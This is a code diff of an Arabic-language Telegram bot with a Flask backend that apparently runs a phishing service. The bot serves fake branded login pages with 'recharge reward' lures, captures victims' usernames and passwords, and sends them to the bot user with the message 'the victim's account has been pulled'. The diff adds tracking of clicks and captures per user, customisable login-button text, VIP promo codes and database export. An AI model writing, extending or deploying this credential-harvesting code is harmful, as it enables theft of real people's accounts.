-    kb.row(KeyboardButton(tr(uid, "post_maker_btn")))
+    kb.row(KeyboardButton(tr(uid, "post_maker_btn")), KeyboardButton(tr(uid, "link_stats_btn")))
     if chat_id is not None and is_vip_user(chat_id, username):
         vip_toggle_lbl = VIP_TOGGLE_ALL_BTN_LOCK if is_vip_all_features_open(chat_id, username) else VIP_TOGGLE_ALL_BTN_OPEN
         kb.row(KeyboardButton(vip_toggle_lbl))
@@ -1958,7 +1775,7 @@ def build_post_inline_actions(post_obj, is_saved=False, chat_id=0):
         InlineKeyboardButton(tr(chat_id, "post_btn_edit_txt"), callback_data=f"pst_edit_txt_{pid}"),
         InlineKeyboardButton(tr(chat_id, "post_btn_edit_img"), callback_data=f"pst_edit_img_{pid}"),
         InlineKeyboardButton(tr(chat_id, "post_btn_edit_lnk"), callback_data=f"pst_edit_lnk_{pid}"),
-        InlineKeyboardButton(tr(chat_id, "post_btn_export"), callback_data=f"pst_export_{pid}")
+        InlineKeyboardButton(tr(chat_id, "post_btn_preview_clean"), callback_data=f"pst_export_{pid}")
     )
     kb.add(InlineKeyboardButton(tr(chat_id, "post_btn_update_save"), callback_data=f"pst_save_{pid}"), InlineKeyboardButton(tr(chat_id, "post_btn_delete"), callback_data=f"pst_del_{pid}")) if is_saved else kb.add(InlineKeyboardButton(tr(chat_id, "post_btn_save"), callback_data=f"pst_save_{pid}"))
     return kb.add(InlineKeyboardButton(tr(chat_id, "post_btn_saved_list"), callback_data="pst_list"))
@@ -2041,7 +1858,7 @@ def render_badge_html(page, info, is_index=False, all_items=None, indexes=None):
 def download_telegram_photo_bytes(photo_list):
     finfo = bot.get_file(photo_list[-1].file_id)
     resp = requests.get(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{finfo.file_path}", timeout=15)
-    resp.raise_status()
+    resp.raise_for_status()
     return resp.content, ("image/png" if os.path.splitext(finfo.file_path)[1].lower() == ".png" else "image/jpeg")
 
 
@@ -2061,9 +1878,12 @@ def resolve_uploaded_logo(photo_list):
 def build_admin_inline_keyboard(cfg):
     toggle_label = "👁️ إخفاء زر صورة الإندكس" if cfg.get("show_index_logo_button", True) else "👁️ إظهار زر صورة الإندكس"
     fsub_count = len(list_force_channels())
+    codes_count = len(list_vip_promo_codes())
     return InlineKeyboardMarkup(row_width=2).add(
         InlineKeyboardButton(f"📢 اشتراك إجباري ({fsub_count})", callback_data="adm_fsub_menu"),
         InlineKeyboardButton("🔱 صلاحيات VIP (آيدي/يوزر)", callback_data="adm_vip_menu"),
+        InlineKeyboardButton(f"🎟️ أكواد تفعيل VIP ({codes_count})", callback_data="adm_promo_menu"),
+        InlineKeyboardButton("💾 تصدير نسخة SQLite", callback_data="adm_export_db"),
         InlineKeyboardButton("💳 تعديل وسائل الدفع VIP", callback_data="adm_vip_pay_menu"),
         InlineKeyboardButton("🖼️ تغيير صورة الترحيب", callback_data="adm_set_welcome_photo"),
         InlineKeyboardButton("✍️ تغيير نص الترحيب", callback_data="adm_set_welcome_text"),
@@ -2081,6 +1901,7 @@ def send_admin_panel(chat_id):
         chat_id,
         f"⚙️ <b>لوحة التحكم</b>\n\n"
         f"• قنوات الاشتراك الإجباري: <b>{len(list_force_channels())}</b>\n"
+        f"• أكواد VIP النشطة: <b>{len(list_vip_promo_codes())}</b>\n"
         f"• زر تغيير صورة الإندكس: <b>{'ظاهر ✅' if cfg.get('show_index_logo_button', True) else 'مخفي 🙈'}</b>\n"
         f"• المشتركون في النسخة المدفوعة VIP: <b>{len(list_vip_members())}</b>\n"
         f"• حالة اتصال الحساب (الرد الآلي): <b>{'متصل (متوقف 🛑)' if st.get('is_online') else 'غير متصل (نشط ✅)'}</b>\n"
@@ -2177,13 +1998,14 @@ def callback_post_maker(call):
 def control_panel(m):
     for d in (PENDING_ADMIN_EDIT, POST_BUILDER_STATE): d.pop(m.chat.id, None)
     AWAITING_SHORTEN_INPUT.discard(m.chat.id)
+    AWAITING_PROMO_CODE.discard(m.chat.id)
     bot.send_message(m.chat.id, "⚙️ <b>لوحة التحكم</b>", parse_mode="HTML", reply_markup=build_admin_reply_keyboard(m.chat.id))
     send_admin_panel(m.chat.id)
 
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "📊 الإحصائيات" and m.from_user and m.from_user.id == YOUR_ID)
 def show_stats(m):
-    bot.send_message(m.chat.id, f"📊 <b>إحصائيات البوت:</b>\n\n👥 عدد المستخدمين المسجلين: <b>{len(get_recipient_ids())}</b>\n🔱 مشتركو النسخة المدفوعة VIP: <b>{len(list_vip_members())}</b>\n📢 قنوات الاشتراك الإجباري: <b>{len(list_force_channels())}</b>", parse_mode="HTML")
+    bot.send_message(m.chat.id, f"📊 <b>إحصائيات البوت:</b>\n\n👥 عدد المستخدمين المسجلين: <b>{len(get_recipient_ids())}</b>\n🔱 مشتركو النسخة المدفوعة VIP: <b>{len(list_vip_members())}</b>\n🎟️ أكواد VIP النشطة: <b>{len(list_vip_promo_codes())}</b>\n📢 قنوات الاشتراك الإجباري: <b>{len(list_force_channels())}</b>", parse_mode="HTML")
 
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() == "📢 إشعار جماعي" and m.from_user and m.from_user.id == YOUR_ID)
@@ -2222,6 +2044,39 @@ def callback_admin_actions(call):
         PENDING_ADMIN_EDIT.pop(chat_id, None)
         bot.answer_callback_query(call.id, "↩️ العودة")
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="⚙️ <b>لوحة التحكم</b>\n\nاختر القسم لتعديله 👇", parse_mode="HTML", reply_markup=build_admin_inline_keyboard(cfg))
+    elif data == "adm_export_db":
+        bot.answer_callback_query(call.id, "💾 جاري التصدير...")
+        try:
+            with open(SQLITE_DB_PATH, "rb") as db_f:
+                bot.send_document(chat_id, db_f, caption=f"💾 <b>نسخة احتياطية لقاعدة البيانات</b>\n🕒 <code>{datetime.now().strftime('%Y-%m-%d %H:%M:%S')}</code>", parse_mode="HTML")
+        except Exception as e:
+            bot.send_message(chat_id, f"❌ تعذر تصدير قاعدة البيانات: <code>{escape_html_text(str(e))}</code>", parse_mode="HTML")
+    elif data == "adm_promo_menu":
+        bot.answer_callback_query(call.id, "🎟️ أكواد VIP")
+        codes = list_vip_promo_codes()
+        kb = InlineKeyboardMarkup(row_width=1)
+        kb.add(InlineKeyboardButton("➕ إنشاء كود تفعيل VIP جديد", callback_data="adm_promo_add"))
+        for idx, c in enumerate(codes[:15]):
+            kb.add(InlineKeyboardButton(f"🗑️ حذف {c['code']} ({c['used_count']}/{c['max_uses']})", callback_data=f"adm_promo_del_{c['code']}"))
+        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
+        lines = [f"• <code>{c['code']}</code> | ⏳ {c['duration_label']} | 👥 {c['used_count']}/{c['max_uses']}" for c in codes]
+        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="🎟️ <b>إدارة أكواد تفعيل VIP</b>\n\n" + ("\n".join(lines) if lines else "لا توجد أكواد منشأة حالياً."), parse_mode="HTML", reply_markup=kb)
+    elif data == "adm_promo_add":
+        PENDING_ADMIN_EDIT[chat_id] = {"action": "promo_add"}
+        bot.answer_callback_query(call.id, "➕ جاهز")
+        bot.send_message(chat_id, "🎟️ <b>إنشاء كود تفعيل VIP</b>\n\nأرسل <b>المدة وعدد الاستخدامات</b> (مثال: <code>1d 5</code> لكود يوم واحد لـ 5 مستخدمين، أو <code>7d 1</code> لأسبوع لمستخدم واحد، أو <code>perm 10</code> لكود دائم لـ 10 مستخدمين):", parse_mode="HTML")
+    elif data.startswith("adm_promo_del_"):
+        pcode = data.replace("adm_promo_del_", "", 1)
+        delete_vip_promo_code(pcode)
+        bot.answer_callback_query(call.id, "🗑️ تم حذف الكود")
+        codes = list_vip_promo_codes()
+        kb = InlineKeyboardMarkup(row_width=1)
+        kb.add(InlineKeyboardButton("➕ إنشاء كود تفعيل VIP جديد", callback_data="adm_promo_add"))
+        for c in codes[:15]:
+            kb.add(InlineKeyboardButton(f"🗑️ حذف {c['code']} ({c['used_count']}/{c['max_uses']})", callback_data=f"adm_promo_del_{c['code']}"))
+        kb.add(InlineKeyboardButton("↩️ رجوع", callback_data="adm_back"))
+        lines = [f"• <code>{c['code']}</code> | ⏳ {c['duration_label']} | 👥 {c['used_count']}/{c['max_uses']}" for c in codes]
+        bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text="🎟️ <b>إدارة أكواد تفعيل VIP</b>\n\n" + ("\n".join(lines) if lines else "لا توجد أكواد منشأة حالياً."), parse_mode="HTML", reply_markup=kb)
     elif data == "adm_fsub_menu":
         bot.answer_callback_query(call.id, "📢 اشتراك إجباري")
         chs = list_force_channels()
@@ -2344,10 +2199,16 @@ def callback_admin_actions(call):
         ik, info = data.replace("adm_pick_idx_", ""), indexes.get(data.replace("adm_pick_idx_", ""))
         if not info: return
         bot.answer_callback_query(call.id, "تعديل")
-        kb = InlineKeyboardMarkup(row_width=1).add(InlineKeyboardButton("🖼️ تغيير الصورة", callback_data=f"adm_idx_logo_{ik}"), InlineKeyboardButton("🎁 تغيير المكافأة", callback_data=f"adm_idx_reward_{ik}"), InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_idx_url_{ik}"), InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_indexes"))
+        kb = InlineKeyboardMarkup(row_width=1).add(
+            InlineKeyboardButton("🖼️ تغيير الصورة", callback_data=f"adm_idx_logo_{ik}"),
+            InlineKeyboardButton("🎁 تغيير المكافأة", callback_data=f"adm_idx_reward_{ik}"),
+            InlineKeyboardButton("🔘 تغيير نص زر الدخول", callback_data=f"adm_idx_btn_{ik}"),
+            InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_idx_url_{ik}"),
+            InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_indexes")
+        )
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text=f"{info['emoji']} <b>إعدادات {info['name']}</b>", parse_mode="HTML", reply_markup=kb)
-    elif data.startswith(("adm_idx_logo_", "adm_idx_reward_", "adm_idx_url_")):
-        for pfx, act, prm in [("adm_idx_logo_", "index_logo", "🖼️ أرسل الصورة أو رابطها."), ("adm_idx_reward_", "index_reward", "🎁 أرسل النص الجديد."), ("adm_idx_url_", "index_url", "🔗 أرسل الرابط الجديد.")]:
+    elif data.startswith(("adm_idx_logo_", "adm_idx_reward_", "adm_idx_btn_", "adm_idx_url_")):
+        for pfx, act, prm in [("adm_idx_logo_", "index_logo", "🖼️ أرسل الصورة أو رابطها."), ("adm_idx_reward_", "index_reward", "🎁 أرسل النص الجديد."), ("adm_idx_btn_", "index_btn_text", "🔘 أرسل نص زر الدخول الجديد:"), ("adm_idx_url_", "index_url", "🔗 أرسل الرابط الجديد.")]:
             if data.startswith(pfx):
                 ik = data.replace(pfx, "")
                 if ik in indexes:
@@ -2364,10 +2225,15 @@ def callback_admin_actions(call):
         pk, info = data.replace("adm_pick_plt_", ""), platforms.get(data.replace("adm_pick_plt_", ""))
         if not info: return
         bot.answer_callback_query(call.id, "تعديل")
-        kb = InlineKeyboardMarkup(row_width=1).add(InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_plt_url_{pk}"), InlineKeyboardButton("🖼️ الشعار", callback_data=f"adm_plt_logo_{pk}"), InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_platforms"))
+        kb = InlineKeyboardMarkup(row_width=1).add(
+            InlineKeyboardButton("🔗 رابط التوجيه", callback_data=f"adm_plt_url_{pk}"),
+            InlineKeyboardButton("🔘 تغيير نص زر الدخول", callback_data=f"adm_plt_btn_{pk}"),
+            InlineKeyboardButton("🖼️ الشعار", callback_data=f"adm_plt_logo_{pk}"),
+            InlineKeyboardButton("↩️ رجوع", callback_data="adm_menu_platforms")
+        )
         bot.edit_message_text(chat_id=chat_id, message_id=call.message.message_id, text=f"{info['emoji']} <b>إعدادات {info['name']}</b>", parse_mode="HTML", reply_markup=kb)
-    elif data.startswith(("adm_plt_url_", "adm_plt_logo_")):
-        for pfx, act, prm in [("adm_plt_url_", "platform_url", "🔗 أرسل الرابط."), ("adm_plt_logo_", "platform_logo", "🖼️ أرسل الشعار.")]:
+    elif data.startswith(("adm_plt_url_", "adm_plt_btn_", "adm_plt_logo_")):
+        for pfx, act, prm in [("adm_plt_url_", "platform_url", "🔗 أرسل الرابط."), ("adm_plt_btn_", "platform_btn_text", "🔘 أرسل نص زر الدخول الجديد:"), ("adm_plt_logo_", "platform_logo", "🖼️ أرسل الشعار.")]:
             if data.startswith(pfx):
                 pk = data.replace(pfx, "")
                 if pk in platforms:
@@ -2388,12 +2254,36 @@ def handle_lang_command(m):
 def start(m):
     for d in (PENDING_ADMIN_EDIT, POST_BUILDER_STATE): d.pop(m.chat.id, None)
     AWAITING_SHORTEN_INPUT.discard(m.chat.id)
+    AWAITING_PROMO_CODE.discard(m.chat.id)
     record_user_activity(m)
     if not check_user_access(m): return
     uid = m.from_user.id if m.from_user else m.chat.id
     if str(uid) not in load_user_languages():
         get_user_language(uid, from_user=m.from_user, auto_save_detected=True)
     send_language_selection_prompt(m.chat.id)
+
+
+@bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() in any_ui_button_set("link_stats_btn"))
+def show_user_link_statistics(m):
+    record_user_activity(m)
+    if not check_user_access(m): return
+    _, _, _, all_items = get_runtime_data()
+    stats = get_user_link_stats(m.chat.id)
+    if not stats:
+        bot.send_message(m.chat.id, "📈 <b>إحصائيات روابطك</b>\n\nلا توجد زيارات مسجلة لروابطك حتى الآن.", parse_mode="HTML")
+        return
+    total_clicks = sum(int(s.get("clicks", 0)) for s in stats)
+    total_caps = sum(int(s.get("captures", 0)) for s in stats)
+    lines = []
+    for s in stats[:20]:
+        pinfo = all_items.get(s["page_key"], {})
+        pname = f"{pinfo.get('emoji', '🔗')} {pinfo.get('name', s['page_key'])}"
+        lines.append(f"• <b>{escape_html_text(pname)}</b>: 👁️ {s['clicks']} زيارة | 🎯 {s['captures']} بيانات")
+    bot.send_message(
+        m.chat.id,
+        f"📈 <b>إحصائيات روابطك</b>\n\n👁️ إجمالي الزيارات: <b>{total_clicks}</b>\n🎯 إجمالي البيانات المستلمة: <b>{total_caps}</b>\n\n" + "\n".join(lines),
+        parse_mode="HTML"
+    )
 
 
 @bot.message_handler(func=lambda m: bool(m.text) and m.text.strip() in {VIP_TOGGLE_ALL_BTN_OPEN, VIP_TOGGLE_ALL_BTN_LOCK})
@@ -2436,6 +2326,7 @@ def handle_subscription_message(m):
 def back_to_main_menu(m):
     for d in (PENDING_ADMIN_EDIT, POST_BUILDER_STATE): d.pop(m.chat.id, None)
     AWAITING_SHORTEN_INPUT.discard(m.chat.id)
+    AWAITING_PROMO_CODE.discard(m.chat.id)
     record_user_activity(m)
     if not check_user_access(m): return
     uname = m.from_user.username if m.from_user else None
@@ -2681,7 +2572,25 @@ def handle_pending_text_edits(m):
         else: bot.send_message(m.chat.id, "⚠️ أرسل رابطاً.", parse_mode="HTML")
         return
     if m.chat.id != YOUR_ID: PENDING_ADMIN_EDIT.pop(m.chat.id, None); return
-    if act == "vip_pay_details" and tgt:
+    if act == "promo_add":
+        parts = raw.split()
+        dur_sec, dur_lbl = parse_duration_text(parts[0]) if parts else (None, None)
+        if dur_lbl is None:
+            bot.send_message(m.chat.id, "⚠️ صيغة المدة غير صحيحة. مثال: <code>1d 5</code> أو <code>7d 1</code> أو <code>perm 10</code>", parse_mode="HTML")
+            return
+        max_uses = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 1
+        custom_c = parts[2] if len(parts) > 2 else None
+        PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        promo = create_vip_promo_code(dur_sec, dur_lbl, max_uses=max_uses, custom_code=custom_c)
+        bot.send_message(
+            m.chat.id,
+            f"✅ <b>تم إنشاء كود VIP بنجاح!</b>\n\n"
+            f"🎟️ الكود: <code>{promo['code']}</code>\n"
+            f"⏳ المدة: <b>{promo['duration_label']}</b>\n"
+            f"👥 عدد الاستخدامات: <b>{promo['max_uses']}</b>",
+            parse_mode="HTML"
+        )
+    elif act == "vip_pay_details" and tgt:
         PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         pm = cfg.setdefault("vip_payment_methods", copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS))
         if tgt not in pm: pm[tgt] = copy.deepcopy(DEFAULT_VIP_PAYMENT_METHODS.get(tgt, {"label": tgt, "title": tgt, "details": ""}))
@@ -2720,11 +2629,23 @@ def handle_pending_text_edits(m):
     elif act == "index_reward" and tgt in indexes:
         cfg["indexes"][tgt]["reward"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
         bot.send_message(m.chat.id, "✅ تم التحديث!", parse_mode="HTML")
+    elif act == "index_btn_text" and tgt in indexes:
+        cfg["indexes"][tgt]["btn_text"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        bot.send_message(m.chat.id, "✅ تم تحديث نص زر الإندكس!", parse_mode="HTML")
+    elif act == "platform_btn_text" and tgt in platforms:
+        cfg["platforms"][tgt]["btn_text"] = m.text; save_bot_config(cfg); PENDING_ADMIN_EDIT.pop(m.chat.id, None)
+        bot.send_message(m.chat.id, "✅ تم تحديث نص زر المنصة!", parse_mode="HTML")
 
 
 @bot.message_handler(func=lambda m: bool(m.text))
 def choose_platform(m):
     record_user_activity(m)
+    if m.chat.id in AWAITING_PROMO_CODE:
+        AWAITING_PROMO_CODE.discard(m.chat.id)
+        ok, resp_msg = redeem_vip_promo_code(m.chat.id, m.text)
+        uname = m.from_user.username if m.from_user else None
+        bot.send_message(m.chat.id, resp_msg, parse_mode="HTML", reply_markup=build_main_reply_keyboard(m.chat.id, uname))
+        return
     if not check_user_access(m): return
     if m.chat.id in AWAITING_SHORTEN_INPUT:
         AWAITING_SHORTEN_INPUT.discard(m.chat.id)
@@ -2778,6 +2699,10 @@ def show_platform(platform):
     _, _, indexes, all_items = get_runtime_data()
     if platform not in all_items: return "Not Found", 404
     info, token = all_items[platform], request.args.get("t", "")
+    decoded = decode_payload(token) or {}
+    if decoded.get("chat_id"):
+        record_link_event(decoded.get("chat_id"), platform, event_type="click")
+    btn_label = escape_html_text(info.get("btn_text") or ("تسجيل الدخول" if platform in indexes else f"دخول إلى {info['name']}"))
     if platform in indexes:
         headline = f"<div style='font-size:15px;font-weight:bold;color:{info['color']};margin-bottom:8px;'>{info['short_name']}</div>{info['emoji']} {info['reward']}<br><span style='font-size:15px;opacity:0.95;display:inline-block;margin-top:6px;'>للشحن اضغط تسجيل الدخول</span>"
         return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
@@ -2787,7 +2712,7 @@ def show_platform(platform):
 .logo {{ width: 82px; height: 82px; object-fit: cover; border-radius: 14px; }}
 h2 {{ font-size: 18px; color: {info['text_color']}; margin-bottom: 26px; line-height: 1.6; }}
 button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; box-shadow: 0 4px 12px rgba(0,0,0,0.3); }}
-</style></head><body><div class="box">{render_badge_html(platform, info, True, all_items, indexes)}<h2>{headline}</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>تسجيل الدخول</button></a></div></body></html>"""
+</style></head><body><div class="box">{render_badge_html(platform, info, True, all_items, indexes)}<h2>{headline}</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>{btn_label}</button></a></div></body></html>"""
     return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>body {{ background: {info['bg_blur']}; font-family: Arial, sans-serif; display: flex; flex-direction: column; justify-content: center; align-items: center; min-height: 100vh; margin: 0; padding: 20px; box-sizing: border-box; }}
 .box {{ background: rgba(255, 255, 255, 0.14); backdrop-filter: blur(18px); -webkit-backdrop-filter: blur(18px); border: 1px solid rgba(255, 255, 255, 0.35); padding: 40px 30px; border-radius: 16px; width: 330px; max-width: 92vw; text-align: center; box-shadow: 0 8px 32px rgba(0, 0, 0, 0.35); }}
@@ -2795,7 +2720,7 @@ button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; 
 .logo {{ width: 78px; height: 78px; object-fit: cover; border-radius: 14px; }}
 h2 {{ font-size: 18px; color: #fff; margin-bottom: 28px; line-height: 1.6; text-shadow: 0 1px 4px rgba(0,0,0,0.5); }}
 button {{ width: 100%; padding: 14px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; box-shadow: 0 4px 14px rgba(0,0,0,0.25); }}
-</style></head><body><div class="box">{render_badge_html(platform, info, False, all_items, indexes)}<h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>دخول إلى {info['name']}</button></a></div></body></html>"""
+</style></head><body><div class="box">{render_badge_html(platform, info, False, all_items, indexes)}<h2>{info['emoji']} مرحباً بك، اضغط بالأسفل للمتابعة</h2><a href="/login/{platform}?t={token}" style="text-decoration:none;"><button>{btn_label}</button></a></div></body></html>"""
 
 
 @app.route("/login/<platform>")
@@ -2895,6 +2820,8 @@ def capture():
     msg = f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n🎯 <b>تم سحب حساب الضحية!</b>\n\n📱 الهدف: <b>{label}</b>\n📝 المدخل: <code>{escape_html_text(user)}</code>\n🔑 كلمة المرور: <code>{escape_html_text(pwd)}</code>"
     if pkg: msg += f"\n📦 الباقة المختارة: <b>{escape_html_text(pkg)}</b>"
     target = data.get("chat_id")
+    if target:
+        record_link_event(target, page, event_type="capture")
     _dispatch_captured_payload(target, msg)
     real_url, platform_name = item_info.get("real_url", "https://google.com"), item_info.get("short_name", label)
     done_text = "جاري شحن حسابك وتحويلك إلى" if page in indexes else "جاري تحويلك إلى"
